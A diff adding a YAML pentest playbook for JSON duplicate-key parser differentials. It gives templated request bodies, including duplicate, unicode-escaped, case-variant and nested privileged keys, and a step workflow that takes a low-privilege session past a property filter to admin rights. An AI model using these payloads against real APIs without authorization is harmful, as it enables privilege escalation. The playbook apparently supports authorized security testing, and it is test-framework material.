@@ -1,0 +1,188 @@
+schema_version: "1.1.0"
+id: json-duplicate-key-authz-bypass
+title: "JSON parser differential: duplicate keys past a property filter"
+summary: >
+  When one component checks a JSON body and another component acts on it, the two may
+  parse the same bytes differently. JSON leaves duplicate keys undefined: some parsers
+  keep the FIRST occurrence, most keep the LAST. If the check reads one copy and the
+  handler applies the other, a body carrying the privileged property twice
+  (allowed value + privileged value) passes the check and is applied with the
+  privileged value. Also covers escaped-key and case variants of the same differential.
+category: web-appsec
+tags: [json, parser-differential, mass-assignment, authz, bopla]
+
+target:
+  kind: api
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies to an endpoint that accepts a JSON body updating the caller's own object
+    (profile, settings, signup, invite) and that rejects or ignores a privileged
+    property (role, isAdmin, plan, tenant) when sent on its own.
+  required_signals:
+    - web.input.json_body
+    - access_control.property_level.privileged_field_filtered
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+    description: API base URL.
+  - name: session_token
+    type: token
+    external: true
+    description: The low-privilege session (cookie or bearer) used for every request.
+  - name: write_endpoint
+    type: string
+    description: Method + path that accepts the JSON body (e.g. PATCH /api/me).
+  - name: priv_field
+    type: string
+    description: The filtered privileged property name exactly as the API spells it (e.g. role).
+  - name: allowed_value
+    type: string
+    description: A value of priv_field the filter accepts (usually the current one, e.g. "user").
+  - name: priv_value
+    type: string
+    description: The privileged value (e.g. "admin").
+  - name: filter_behavior
+    type: string
+    description: How the single privileged field was handled - rejected (4xx) or silently dropped.
+
+workflow_start: map-write-surface
+steps:
+  - id: map-write-surface
+    intent: >
+      Find every endpoint that accepts a JSON body describing the caller's own object,
+      and the property that carries privilege. Read API docs/OpenAPI/introspection,
+      responses that echo the object (GET /me), and error messages that list allowed or
+      forbidden fields.
+    impact: read_only
+    consumes: [TARGET_URL, session_token]
+    captures:
+      - name: write_endpoint
+        from: derived
+      - name: priv_field
+        from: response.body
+      - name: allowed_value
+        from: response.body
+    pivots:
+      on_completion: [baseline-filter]
+
+  - id: baseline-filter
+    intent: >
+      Establish the control: send a normal update with priv_field set to priv_value
+      alone. Then READ THE OBJECT BACK to learn what really happened.
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, priv_value]
+    payloads:
+      - '{{write_endpoint}}  Content-Type: application/json  body: {"name":"probe","{{priv_field}}":"{{priv_value}}"}'
+      - "then GET the object (e.g. GET {{TARGET_URL}}/me) and compare {{priv_field}}"
+    captures:
+      - name: filter_behavior
+        from: derived
+    success_indicators:
+      - kind: http
+        match: "4xx naming the field / 'not allowed', OR 2xx but the read-back value is unchanged"
+        confidence: high
+        note: >
+          Either form means a filter exists, which is the precondition for this
+          playbook. If the read-back shows priv_value, there is no filter: it is plain
+          mass assignment, go straight to verify-privilege.
+    pivots:
+      on_success: [duplicate-key]
+      on_failure: [verify-privilege]
+
+  - id: duplicate-key
+    intent: >
+      Send priv_field twice in the same object, in BOTH orders (you do not know which
+      side reads the first copy and which the last). Each request is one raw body.
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, allowed_value, priv_value]
+    payloads:
+      - '{{write_endpoint}}  body (raw string): {"name":"probe","{{priv_field}}":"{{allowed_value}}","{{priv_field}}":"{{priv_value}}"}'
+      - '{{write_endpoint}}  body (raw string): {"{{priv_field}}":"{{priv_value}}","name":"probe","{{priv_field}}":"{{allowed_value}}"}'
+    success_indicators:
+      - kind: http
+        match: "the request is accepted (2xx) where baseline-filter's single privileged field was rejected"
+        confidence: low
+        note: >
+          Acceptance only means the CHECK saw the allowed copy. It proves nothing about
+          what was applied, and the response may echo the checker's view. Always
+          continue to verify-privilege.
+    notes: >
+      The body MUST be written as a literal string. Building it as an object and
+      serializing it (JSON.stringify, json.dumps, requests' json=, a dict literal)
+      silently collapses the duplicate to one key and the test never happens. Keep
+      Content-Type: application/json. Which order works depends on the two parsers:
+      JavaScript JSON.parse, Python json, Go encoding/json and most others keep the
+      LAST duplicate; some streaming/validating parsers and hand-rolled checks stop at
+      the FIRST match. So the classic winning shape is the allowed value first, the
+      privileged value last, but send both orders before concluding.
+    pivots:
+      on_success: [verify-privilege]
+      on_failure: [key-variants]
+
+  - id: key-variants
+    intent: >
+      Same differential through key spelling: the checker matches the key's raw text,
+      the handler sees the decoded/normalized key. Combine each variant with the
+      allowed copy of the real key, and also try each alone.
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, allowed_value, priv_value]
+    payloads:
+      - 'Unicode-escaped key (decoded by the parser, missed by a raw-text check): {"{{priv_field}}":"{{allowed_value}}","r\u006fle":"{{priv_value}}"}   (escape any one letter of priv_field)'
+      - 'Case variant (case-insensitive binder, case-sensitive check): {"{{priv_field}}":"{{allowed_value}}","Role":"{{priv_value}}"}'
+      - 'Nested duplicate, if the object is wrapped: {"user":{"{{priv_field}}":"{{allowed_value}}"},"user":{"{{priv_field}}":"{{priv_value}}"}}'
+    success_indicators:
+      - kind: http
+        match: "accepted where the plain privileged field was rejected"
+        confidence: low
+        note: As with duplicate-key, acceptance is not proof; verify-privilege decides.
+    notes: >
+      In the escaped-key payload the backslash is literal JSON text (\u006f is "o"), so
+      the bytes on the wire must contain backslash-u (6 characters: \u006f); do not let a client re-encode it.
+    pivots:
+      on_success: [verify-privilege]
+      on_failure: [done-negative]
+
+  - id: verify-privilege
+    intent: >
+      Prove the effect, not the acceptance: read the object back and then perform an
+      action only the privileged value allows. If privilege is carried in a token
+      issued at login, obtain a fresh session first (log in again or refresh), since
+      the old token still holds the old claims.
+    impact: state_changing
+    consumes: [priv_field, priv_value, session_token]
+    payloads:
+      - "GET {{TARGET_URL}}/me   (read-back: {{priv_field}} should now be {{priv_value}})"
+      - "re-authenticate if the role lives in the token, then call the privileged endpoint"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "a privileged-only action succeeds (it returned 403 with the original session)"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - the privileged value was applied past the property filter and the privileged action works.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the check and the handler agree on every variant (or reject duplicate
+      keys outright, e.g. a strict parser returning 400 "duplicate key").
+    impact: read_only
+
+verified_against:
+  provenance: authored_unverified
+  date: "2026-12-06"
+  source: "https://bishopfox.com/blog/json-interoperability-vulnerabilities"
+
+references:
+  - "https://bishopfox.com/blog/json-interoperability-vulnerabilities"
+  - "RFC 8259 section 4 (object member names SHOULD be unique; behavior with duplicates is unpredictable)"
+  - "OWASP API Security Top 10 - API3:2023 Broken Object Property Level Authorization"
+  - "CWE-436 (Interpretation Conflict)"
